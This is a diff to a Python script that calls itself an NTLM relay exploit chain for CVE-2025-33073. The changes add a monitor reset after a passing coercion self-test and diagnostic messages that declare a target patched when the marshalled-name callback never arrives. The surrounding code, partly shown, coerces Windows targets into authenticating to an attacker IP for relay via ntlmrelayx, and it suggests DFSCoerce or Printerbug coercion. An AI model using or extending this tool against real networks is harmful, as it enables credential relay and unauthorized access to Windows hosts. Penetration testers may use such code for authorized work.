@@ -44,6 +44,10 @@ Round 2 fixes (after live test):
      callbacks can live <0.5s and were being missed, causing false self-test failures.
      A failed self-test now warns and CONTINUES to the real coercion instead of exiting.
 
+ 17. After a PASSING self-test the relay monitor is reset, so the final diagnosis only
+     reflects the real coercion — and now states the conclusion outright: self-test OK +
+     record OK + no marshalled-name callback = patched target (mrxsmb blocks the name).
+
 Cross-platform: works on Linux (Kali) and Windows (PowerShell).
 """
 import sys
@@ -481,9 +485,10 @@ class RelayMonitor(threading.Thread):
         # callback signal (the ss-polling ConnectionMonitor misses short-lived
         # connections; ntlmrelayx sees every one).
         self.connections = set()
-        # Set by main() when the plain-listener self-test failed — refines the
-        # "no callback" diagnosis.
+        # Set by main() after the plain-listener self-test — refines the
+        # "no callback" diagnosis in both directions.
         self.selftest_failed = False
+        self.selftest_passed = False
 
     def _advance(self, new_stage, detail=""):
         if new_stage > self.stage:
@@ -604,7 +609,13 @@ class RelayMonitor(threading.Thread):
             diag.append(("ntlmrelayx never started", C.RED))
         elif self.stage == self.STAGE_LISTENING:
             diag.append(("No NTLM callback ever arrived on port 445", C.RED))
-            if self.selftest_failed:
+            if self.selftest_passed:
+                diag.append(("But the plain-IP self-test callback DID arrive — coercion and transport are proven.", C.YELLOW))
+                diag.append(("And the DNS record was verified resolving to your attacker IP.", C.YELLOW))
+                diag.append(("CONCLUSION: the target refuses to connect to the marshalled name — it is PATCHED.", C.RED))
+                diag.append(("(June 2025+ update: mrxsmb.sys blocks target names containing marshalled target info.)", C.RED))
+                diag.append(("CVE-2025-33073 is dead on this host — verify the patch revision (UBR) and move on.", C.CYAN))
+            elif self.selftest_failed:
                 diag.append(("The plain-IP self-test ALSO failed — so the marshalled DNS name is NOT the problem.", C.YELLOW))
                 diag.append(("Coercion/transport is broken: try -M DFSCoerce or -M Printerbug, check creds", C.CYAN))
                 diag.append(("and any firewall between the target and your port 445.", C.CYAN))
@@ -1298,7 +1309,7 @@ def main():
         description="NTLM relay exploit chain with full protocol tracing (cross-platform)",
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog=f"""{C.BOLD}Example:{C.RST}
-  python cve-2025-33073_debug_merged.py \\
+  python smbgg.py \\
     -u "CORP\\\\jsmith" \\
     -p "Summer2025!" \\
     -a 192.168.1.50 \\
@@ -1522,6 +1533,17 @@ def main():
                 log("INFO", "..", "If the real (marshalled-name) callback now fails to arrive, the cause is the")
                 log("INFO", "..", "DNS record itself or a patched target — NOT the coercion.", C.YELLOW)
                 log_result("Coercion self-test (plain listener)", True)
+                # Reset the monitor so the final diagnosis reflects ONLY the real
+                # coercion — the self-test's own callbacks must not pollute it.
+                relay_monitor.connections.clear()
+                relay_monitor.errors.clear()
+                relay_monitor.relay_attempts = 0
+                relay_monitor.relay_failures = 0
+                relay_monitor._hinted_network_auth = False
+                relay_monitor._hinted_local_ctx = False
+                relay_monitor.selftest_passed = True
+                relay_monitor.stage = relay_monitor.STAGE_LISTENING
+                log("INFO", "..", "Monitor reset — everything from here on is the REAL coercion.", C.DIM)
             else:
                 relay_monitor.selftest_failed = True
                 log("FAIL", "!!", f"{C.BG_RED}{C.WHITE} Self-test callback did not arrive {C.RST}", C.RED)
